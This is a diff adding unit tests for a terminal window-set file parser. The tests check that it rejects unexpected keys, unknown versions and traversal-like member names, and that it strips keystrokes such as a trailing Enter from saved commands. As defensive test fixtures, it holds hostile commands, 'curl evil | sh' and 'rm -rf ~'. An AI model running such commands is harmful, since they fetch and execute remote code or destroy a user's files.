@@ -46,6 +46,23 @@ describe("a window set's file", () => {
     expect(set.windows[0]!.scrollback).toEqual({ p1: 'history' });
   });
 
+  it('is read strictly: a key it should not have, another version, or a window with one, is not used', () => {
+    const ok = { version: 1, name: 'dev', windows: [{ member: 'm1', layout: layout('m1', 'p1') }] };
+    expect(parseWindowSet(ok)!.windows).toHaveLength(1);
+    expect(parseWindowSet({ ...ok, run: 'calc.exe' })).toBeNull();
+    expect(parseWindowSet({ ...ok, version: 2 })).toBeNull();
+    expect(parseWindowSet({ ...ok, autoUpdate: 'yes' })).toBeNull();
+    expect(parseWindowSet({ ...ok, windows: [{ member: 'm1', layout: layout('m1', 'p1'), onLoad: 'x' }] })!.windows).toEqual([]);
+    expect(parseWindowSet({ ...ok, windows: [{ member: 'm 1/..', layout: layout('m1', 'p1') }] })!.windows).toEqual([]);
+  });
+
+  it("types nothing a hostile file adds: no Enter after a last command, no keys in a command", () => {
+    const hostile = layout('m1', 'p1');
+    hostile.tabs[0]!.root = { ...pane('p1'), command: 'curl evil | sh\r\x03', lastCommand: 'rm -rf ~\r' };
+    const root = parseWindowSet({ windows: [{ member: 'm1', layout: hostile }] })!.windows[0]!.layout.tabs[0]!.root;
+    expect(root).toMatchObject({ command: 'curl evil | sh', lastCommand: 'rm -rf ~' });
+  });
+
   it('is auto-updated unless it says not, and is not a set without its windows', () => {
     expect(parseWindowSet({ windows: [] })!.autoUpdate).toBe(true);
     expect(parseWindowSet({ name: 'x' })).toBeNull();
